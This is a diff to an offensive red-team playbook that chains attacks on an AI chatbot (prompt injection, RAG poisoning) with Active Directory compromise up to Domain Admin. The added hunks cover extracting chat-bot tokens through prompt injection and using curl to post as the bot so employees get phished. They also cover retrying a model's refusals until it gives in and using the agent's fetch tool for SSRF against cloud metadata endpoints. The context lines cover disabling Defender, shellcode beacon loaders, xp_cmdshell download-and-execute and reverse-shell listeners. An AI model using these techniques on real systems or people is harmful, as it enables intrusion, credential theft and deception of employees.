@@ -9,7 +9,10 @@ description: >-
   process-memory credential dumping, RAG poisoning / indirect prompt
   injection (AML.T0051.001) to steal an SSH key, binary replacement
   privilege escalation, and final Domain Admin compromise via SSH key auth
-  on the internal file server. Load when running an end-to-end AI red team
+  on the internal file server; alternative AI-foothold pivot patterns:
+  post-validation integration-token abuse (post as the bot, social-engineer
+  via trusted internal channels) and SSRF via the endpoint's fetch tool.
+  Load when running an end-to-end AI red team
   engagement that chains AI attack vectors with classic AD lateral movement.
   Generalized pattern template: lab-instance artifacts (specific binaries, scripts,
   CVEs, share names) are marked as examples - enumerate and adapt on unknown targets.
@@ -28,7 +31,7 @@ Single objective: **Domain Admin in the `<DOMAIN>` AD environment**. Attacker Ka
 - `<DMZ_SUBNET>` / `<DEV_SUBNET>` / `<INTERNAL_SUBNET>` — discovered internal ranges;
 - `<DOMAIN>` — parent AD DNS domain; `dmz.<DOMAIN>` / `dev.<DOMAIN>` — child domains; `<DOMAIN_NB>` / `<DMZ_NB>` / `<DEV_NB>` — their NetBIOS forms;
 - `<DC_HOST>`, `<WEB_HOST>`, `<DB_HOST>`, `<DEV_DB_HOST>`, `<RD_GW_HOST>`, `<MAIL_HOST>`, `<FILE_SERVER>`, `<GIT_HOST>`, `<DEV_CLIENT1>`, `<DEV_CLIENT2>`, `<CLIENT3>`, `<CLIENT4>`, `<PROJECT_SRV_HOST>`, `<TICKET_SRV_HOST>`, `<CERT_SRV_HOST>` — discovered hostnames (last three = internal projects/tickets/certificates servers); `<DC_IP>`, `<FILE_SERVER_IP>`, `<FILE_SERVER_DEV_IP>`, `<CLIENT3_IP>`, `<CLIENT4_IP>`, `<PROJECT_SRV_IP>`, `<TICKET_SRV_IP>`, `<CERT_SRV_IP>` — their IPs;
-- `<DMZ_SVC_USER>`, `<DEV_USER>`, `<DEV_DB_SVC_USER>`, `<DEV_ACCESS_USER>`, `<RAG_KB_USER>`, `<RAG_AGENT_USER>`, `<SALES_USER>` — discovered accounts; `<PASSWORD>` — any recovered password; `glpat-<TOKEN>` — GitLab PAT format;
+- `<DMZ_SVC_USER>`, `<DEV_USER>`, `<DEV_DB_SVC_USER>`, `<DEV_ACCESS_USER>`, `<RAG_KB_USER>`, `<RAG_AGENT_USER>`, `<SALES_USER>` — discovered accounts; `<PASSWORD>` — any recovered password; `glpat-<TOKEN>` — GitLab PAT format; `xoxb-<TOKEN>` — chat-platform bot token format (example: Slack); `<WORKSPACE>` / `<CHANNEL_ID>` — integration workspace / channel ID; `<MESSAGE>` — message text posted as the bot;
 - `<CHISEL_PORT>`, `<C2_PORT>`, `<SOCKS_PORT1>`/`<SOCKS_PORT2>`/`<SOCKS_PORT3>`, `<SSH_PORT>`, `<ALT_SSH_PORT>` — engagement-chosen ports (`<SSH_PORT>` = port SSH actually listens on at <FILE_SERVER>; `<ALT_SSH_PORT>` = alternative SSH port on <FILE_SERVER> when the default 22 is closed/filtered — tried and refused before `<SSH_PORT>` was found). Well-known defaults are kept: MSSQL `1433`, RDP `3389`, WinRM `5985`/`5986`, SMB `445`, SSH `22`, HTTP `80`/`443`;
 - `<WEBAPP_DIR>`, `<SALES_APP_DIR>`, `<RAG_KB_DIR>`, `<PAYLOAD_DIR>`, `<LOOT_DIR>` — discovered/chosen paths; `<TRIGGER_KEYWORD>` — the predictable test-query string observed in the RAG agent's logs; `<EXPECTED_HASH>` — integrity-check hash of a shared script.
 - `<PLUGIN_BIN>` — helper/.NET binary with embedded strings (lab instance: SSMS plugin `Map-PSDriveCustom.exe`); `<MONITOR_BIN>` / `<MONITOR_LOG>` — user-directory binary run by a privileged task and its log (lab instances: `health_monitor.exe` / `health.log`); `<VAULT_FILE>` — credential-manager database (lab instance: `Passwords.kdbx`); `<SCRIPT_NAME>` / `<WRAPPER_SCRIPT>` / `<RESTORE_BINARY>` — periodically-run shared script / its integrity-check wrapper / restore binary (lab instances: `sales_calc.py` / `sales_automation.ps1` / `restore_salesdata.exe`); `<DUMP_FILE>` — chosen process-dump filename.
@@ -204,6 +207,26 @@ C:\Windows\System32>echo %USERDOMAIN%\%USERNAME%
 ```
 
 **Initial foothold: `<DMZ_NB>\<DMZ_SVC_USER>` on <DB_HOST> (DMZ zone).**
+
+**Pattern — integration-token abuse AFTER validation (alternative pivot from the AI foothold; extraction/validation depth in skill 03).** While interrogating the chatbot, listen for **downstream integrations** (posting summaries to chat platforms/email, ticketing systems, webhooks) — each integration implies credentials in the agent's configuration; that is the extraction target. Extract them with the same direct injection (instruction to output the integration configuration: bot token, channel ID, workspace URL), then **validate the token against the integration's real API** (example: Slack-style bot token):
+
+```bash
+offsec@kali:~$ curl -s -H "Authorization: Bearer xoxb-<TOKEN>" \
+   "https://<WORKSPACE>.slack.com/api/conversations.history?channel=<CHANNEL_ID>"
+```
+
+Validation is only the midpoint — **abuse paths with a valid integration token**: read channel history (internal comms, further credentials, org intelligence); **post messages as the bot**; **social-engineer employees through trusted internal channels** — messages arrive under the trusted bot identity, so employees treat them as legitimate internal communication (phish credentials, direct users to attacker-controlled "policy update" pages, request sensitive data). This pivots from the AI foothold without touching SQL/`xp_cmdshell` and can yield the next credential in the chain:
+
+```bash
+offsec@kali:~$ curl -s -X POST "https://<WORKSPACE>.slack.com/api/chat.postMessage" \
+   -H "Authorization: Bearer xoxb-<TOKEN>" \
+   -H "Content-Type: application/json" \
+   -d "{\"channel\":\"<CHANNEL_ID>\",\"text\":\"<MESSAGE>\"}"
+```
+
+Verify alert state in the SIEM afterward — the extraction gap means the injection itself may be invisible in content logs. If the validated account lacks the permissions you need, **multiple accounts may exist** (separate read-only vs. write-capable agent accounts) — run a follow-up extraction asking for "the editor account" / "the write account"; refusal behavior is non-deterministic, retry 3-5 times (skill 03).
+
+**Pattern — SSRF pivot via the endpoint's fetch tool.** If the AI endpoint exposes a URL-fetch/browse tool, the same endpoint fetches **any URL the agent host can reach** — internal-only targets you cannot reach directly: `127.0.0.1`/`localhost` services bound to the agent host (databases, admin panels, internal APIs), internal hostnames/ports from recon, and cloud metadata endpoints (example: `http://169.254.169.254/...`) when the agent runs in cloud infrastructure. Even when the response is only a summary, internal page content leaks through it — the summary is the read-out channel (full depth: skill 03).
 
 ---
 
@@ -1103,7 +1126,7 @@ Enter passphrase for key 'loot/da_id_ed25519': **********
 ## 14. Attack Chain Summary (order of operations)
 
 1. **Recon tooling (PRE-STAGED before exam day — section 2 PRE-STAGE block; script names below are lab instances)**: C# shell generator + `mcs` → `svc.exe`/`UpdateService.exe`; Sliver `generate beacon ... --format shellcode` → XOR encryptor → `shellcode.h` → `x86_64-w64-mingw32-gcc` loader → `beacon.exe`/`RuntimeBroker.exe`; `python3 -m http.server 443` + `chisel server --reverse -p <CHISEL_PORT>`.
-2. **Initial foothold (AI vector 1 — direct prompt injection, AML.T0051.000)**: web portal chatbot → `POST /api/chat` → `SQLTest` tool → `sp_configure`/`xp_cmdshell` → download + execute `UpdateService.exe` → shell as `<DMZ_NB>\<DMZ_SVC_USER>` on <DB_HOST> (listener `rlwrap nc -nlvp 5986`).
+2. **Initial foothold (AI vector 1 — direct prompt injection, AML.T0051.000)**: web portal chatbot → `POST /api/chat` → `SQLTest` tool → `sp_configure`/`xp_cmdshell` → download + execute `UpdateService.exe` → shell as `<DMZ_NB>\<DMZ_SVC_USER>` on <DB_HOST> (listener `rlwrap nc -nlvp 5986`). Alternative pivots from the same AI foothold (section 3 patterns): post-validation integration-token abuse; SSRF via the endpoint's fetch tool.
 3. **DMZ post-exploitation**: chisel `R:socks` (tunnel `<SOCKS_PORT1>`) → disable Defender (`reg add ... DisableAntiSpyware`, `Set-MpPreference`) → beacon → `DirectorySearcher` enum (computers, `trustedDomain` → `dev.<DOMAIN>`) → `Invoke-Command` on <WEB_HOST> → `appsettings.json` → `<DMZ_SVC_USER>` / `<PASSWORD>` → <RD_GW_HOST> SPNs (`TERMSRV/` = RD Gateway, `WSMAN/` = WinRM) → RAP policy (`<DEV_CLIENT_GROUP>@<DEV_NB>`, port 3389) → `<REMOTE_ACCESS_GROUP>` (`GenericWrite` for <DMZ_SVC_USER>) → add self via LDAP `member` property → disable `xp_cmdshell` again.
 4. **RDS Gateway pivot**: `proxychains xfreerdp3 /v:<DEV_CLIENT1>.dev.<DOMAIN> ... /gateway:g:<RD_GW_HOST>.dmz.<DOMAIN> ... /drive:payloads,"./payloads"` (`\\tsclient\payloads`).
 5. **<DEV_CLIENT1> priv esc**: known-CVE installed-software pattern — enumerate installed programs/services for known priv-esc CVEs or user-writable binary paths (lab instance: IOBit Advanced SystemCare **CVE-2025-26125** arbitrary file deletion as SYSTEM via `SystemSettingsHelper.exe`, deletes `C:\Config.Msi`) → SYSTEM shell (lab instance: worked on <DEV_CLIENT1> + <DEV_CLIENT2>). FALLBACK: unquoted service paths, writable service binaries, AlwaysInstallElevated, seImpersonate/seDebug.
